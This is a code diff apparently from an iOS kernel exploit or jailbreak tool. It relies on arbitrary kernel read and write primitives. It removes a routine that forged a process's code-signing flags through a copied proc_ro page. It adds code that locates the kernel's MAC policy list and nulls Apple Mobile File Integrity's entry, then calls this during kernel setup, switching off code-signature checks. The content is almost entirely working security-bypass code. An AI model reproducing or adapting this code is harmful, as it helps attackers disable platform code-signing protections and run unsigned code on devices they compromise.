@@ -83,46 +83,67 @@ static uint64_t proc_by_pid(pid_t want) {
     return 0;
 }
 
-// The code signing flags of a process live in proc_ro (bsd/sys/proc_ro.h): pr_proc (0), pr_task (8),
-// p_uniqueid (16), p_idversion (24), p_orig_ppid (28), p_orig_ppidversion (32), p_csflags (36).
-// CS_DEBUGGED (0x10000000) marks a process that may run pages whose signature does not check out.
-// proc_ro is a read-only page (a store there faults: panic 19:37:35), so the whole structure is copied to the
-// kernel scratch window (writable; the socket carrier only uses its 0x2810 cell), p_csflags is set in the copy,
-// and proc->p_proc_ro is pointed at it - the same swap xnu does when it updates cs flags.
-static uint64_t gSavedRO, gSavedProc; static pid_t gSavedPid;
-int fc_cs_debug(pid_t pid) {
-    uint64_t p = proc_by_pid(pid);
-    if (!p) { L(@"[K] csflags: pid %d not in allproc", pid); return -1; }
-    uint64_t raw = 0;
-    if (fc_kread(p + gLayout.procROOffset, &raw, 8)) return -1;
-    uint64_t ro = fc_strip(raw);
-    uint8_t buf[0x200];
-    if (fc_kread(ro, buf, sizeof buf)) return -1;
-    for (int i = 0; i < 32; i++) L(@"[K] proc_ro[%d]: 0x%llx", i, *(uint64_t *)(buf + i * 8));
-    uint32_t old = *(uint32_t *)(buf + 0x24), want = old | 0x10000000u;
-    L(@"[K] csflags: pid %d proc 0x%llx ro 0x%llx raw 0x%llx: 0x%08x", pid, p, ro, raw, old);
-    if (want == old) return 0;
-    uint64_t base = 0, size = 0;
-    if (!krw_ext_scratch(&base, &size)) { L(@"[K] csflags: no scratch window"); return -1; }
-    base += gInfo.kernelSlide;
-    *(uint32_t *)(buf + 0x24) = want;
-    for (int i = 0; i < (int)sizeof buf; i += 8)
-        if (fc_kwrite64("csflags copy", base + i, *(uint64_t *)(buf + i), 0)) return -1;
-    if (fc_kwrite64("p_proc_ro", p + gLayout.procROOffset, base, 0)) return -1;
-    gSavedRO = raw; gSavedProc = p; gSavedPid = pid;
-    uint64_t chk = 0; uint32_t chkFlags = 0;
-    fc_kread(p + gLayout.procROOffset, &chk, 8);
-    fc_kread(fc_strip(chk) + 0x24, &chkFlags, 4);
-    L(@"[K] csflags: pid %d p_proc_ro 0x%llx -> 0x%llx (flags 0x%08x -> 0x%08x); reads back 0x%llx flags 0x%08x", pid, raw, base, old, want, chk, chkFlags);
+// The MAC framework walks mac_policy_list (security/mac_internal.h: numloaded, max, maxindex, staticmax,
+// chunks, freehint, then entries - one { struct mac_policy_conf *mpc } each) on every check and skips a
+// NULL mpc. Clearing AMFI's entry turns its hooks (mpo_vnode_check_signature, slot 304 of mpc->mpc_ops,
+// see MAC_CHECK) off for the moment. The list is found by shape in the kernel's data; the AMFI entry is
+// the one whose mpc_ops[304] is the hook address kpf derived.
+static uint64_t gMacSlotAddr, gMacSavedMpc;
+
+static int mac_conf_is_amfi(uint64_t mpc, uint64_t hook) {
+    uint64_t ops = 0, fn = 0;
+    if (fc_kread(mpc + 0x20, &ops, 8)) return 0;          // mac_policy_conf->mpc_ops
+    ops = fc_strip(ops);
+    if (!kptr(ops)) return 0;
+    if (fc_kread(ops + 304 * 8, &fn, 8)) return 0;         // mpo_vnode_check_signature
+    return fc_strip(fn) == hook;
+}
+
+int fc_mac_disable(void) {
+    if (gMacSlotAddr) return 0;
+    uint64_t hook = krw_amfi_vnode_check_signature();
+    if (!hook) { L(@"[K] mac: no AMFI hook from kpf"); return -1; }
+    hook += gInfo.kernelSlide;
+    static const uint64_t segs[2][2] = { { 0xfffffff00ad1c000ull, 0x264000ull }, { 0xfffffff007bc8000ull, 0x548000ull } };
+    for (int s = 0; s < 2 && !gMacSlotAddr; s++) {
+        uint64_t base = segs[s][0] + gInfo.kernelSlide, size = segs[s][1];
+        uint8_t *buf = malloc((size_t)size);
+        if (!buf) return -1;
+        uint64_t got = 0;
+        while (got < size) {
+            uint32_t n = (uint32_t)(size - got > 0x10000 ? 0x10000 : size - got);
+            if (fc_kread(base + got, buf + got, n)) break;
+            got += n;
+        }
+        L(@"[K] mac: scanned 0x%llx bytes at 0x%llx", got, base);
+        for (uint64_t off = 0; off + 32 <= got && !gMacSlotAddr; off += 8) {
+            uint32_t *w = (uint32_t *)(buf + off);
+            if (w[0] < 1 || w[0] > 16 || w[1] < w[0] || w[1] > 1024 || w[3] > w[1]) continue;
+            uint64_t entries = *(uint64_t *)(buf + off + 24);
+            if (!kptr(entries)) continue;
+            uint32_t i = 0;
+            for (; i < w[1] && i < 64; i++) {
+                uint64_t mpc = 0;
+                if (fc_kread(entries + 8 * i, &mpc, 8)) break;
+                if (!kptr(mpc)) continue;
+                if (!mac_conf_is_amfi(fc_strip(mpc), hook)) continue;
+                gMacSlotAddr = entries + 8 * i; gMacSavedMpc = mpc;
+                L(@"[K] mac: mac_policy_list at 0x%llx: AMFI is entry %u (mpc 0x%llx)", base + off, i, mpc);
+                break;
+            }
+        }
+        free(buf);
+    }
+    if (!gMacSlotAddr) { L(@"[K] mac: AMFI entry not found"); return -1; }
+    if (fc_kwrite64("mac entry", gMacSlotAddr, 0, 0)) return -1;
+    L(@"[K] mac: entry at 0x%llx cleared to NULL", gMacSlotAddr);
     return 0;
 }
-int fc_cs_restore(pid_t pid) {
-    if (!gSavedPid || gSavedPid != pid) return -1;
-    uint64_t p = proc_by_pid(pid);
-    if (p != gSavedProc) { L(@"[K] csflags: pid %d proc moved (0x%llx != 0x%llx), not restored", pid, p, gSavedProc); gSavedPid = 0; return -1; }
-    int r = fc_kwrite64("p_proc_ro", p + gLayout.procROOffset, gSavedRO, 0);
-    L(@"[K] csflags: pid %d p_proc_ro restored to 0x%llx (%d)", pid, gSavedRO, r);
-    gSavedPid = 0;
+int fc_mac_restore(void) {
+    if (!gMacSlotAddr) return -1;
+    int r = fc_kwrite64("mac entry", gMacSlotAddr, gMacSavedMpc, 0);
+    L(@"[K] mac: AMFI entry restored to 0x%llx (%d)", gMacSavedMpc, r);
+    gMacSlotAddr = 0;
     return r;
 }
 
@@ -307,7 +328,7 @@ int kernel_run(void (*hook)(void)) {
         gProc = find_proc(); for (int i = 0; i < 4 && !gProc; i++) { usleep(300000); gProc = find_proc(); }
         if (!gProc || fc_kread(gProc + gLayout.procROOffset, &ro, 8) || fc_kread(fc_strip(ro), &back, 8) || fc_kread(fc_strip(ro) + 8, &task, 8) ||
             ((fc_strip(back) ^ gProc) & 0x00ffffffffffffffull) || !kptr(fc_strip(task))) { L(@"[K] RESULT: own proc / task not found (proc 0x%llx ro 0x%llx task 0x%llx)", gProc, ro, task); }
-        else { gTask = fc_strip(task); L(@"[K] %.1f s: proc 0x%llx task 0x%llx", CFAbsoluteTimeGetCurrent() - t0, gProc, gTask); amfi_apply(); hook(); rc = 0; }
+        else { gTask = fc_strip(task); L(@"[K] %.1f s: proc 0x%llx task 0x%llx", CFAbsoluteTimeGetCurrent() - t0, gProc, gTask); amfi_apply(); fc_mac_disable(); hook(); rc = 0; }
     } while (0);
     if (gBulk) { krw_kread_bulk_session_end(); gBulk = 0; }
     int closed = krw_deinit();
